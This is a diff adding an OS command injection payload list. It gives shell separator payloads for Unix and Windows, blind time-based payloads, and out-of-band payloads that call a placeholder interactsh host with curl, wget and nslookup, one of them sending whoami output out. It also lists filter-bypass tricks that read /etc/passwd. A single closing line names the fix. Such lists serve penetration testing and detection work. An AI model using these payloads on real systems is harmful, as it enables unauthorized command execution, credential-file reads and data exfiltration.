@@ -1,0 +1,51 @@
+# OS command injection. Inject into params that reach a shell (ping, convert, export, dns...).
+
+## --- Separators (chain your command after the app's) ---
+; id
+| id
+|| id
+& id
+&& id
+`id`
+$(id)
+%0a id            # newline
+%0d%0a id
+; id #
+' ; id ; '
+" ; id ; "
+| whoami
+& whoami
+
+## --- Windows ---
+& dir
+| dir
+&& whoami
+| whoami
+%0a whoami
+
+## --- Blind: time-based proof (no output shown) ---
+; sleep 5
+| sleep 5
+&& sleep 5
+`sleep 5`
+$(sleep 5)
+& ping -n 6 127.0.0.1      # Windows ~5s
+| ping -c 5 127.0.0.1      # Unix
+
+## --- Blind: out-of-band (needs OOB/interactsh host) ---
+; nslookup YOUR-OOB.oast.fun
+| curl http://YOUR-OOB.oast.fun/
+& nslookup YOUR-OOB.oast.fun
+`wget http://YOUR-OOB.oast.fun/`
+$(curl http://YOUR-OOB.oast.fun/?x=`whoami`)
+
+## --- Filter bypasses (spaces/keywords blocked) ---
+;id${IFS}                     # ${IFS} = space
+;cat${IFS}/etc/passwd
+;c''at /etc/passwd            # quote insertion
+;c\at /etc/passwd            # backslash insertion
+;/???/??t /etc/passwd         # wildcards
+;$(printf '\x69\x64')         # hex-built 'id'
+{cat,/etc/passwd}             # brace expansion (no spaces)
+
+# Fix: never pass input to a shell. Use exec with an argument array + allow-list.
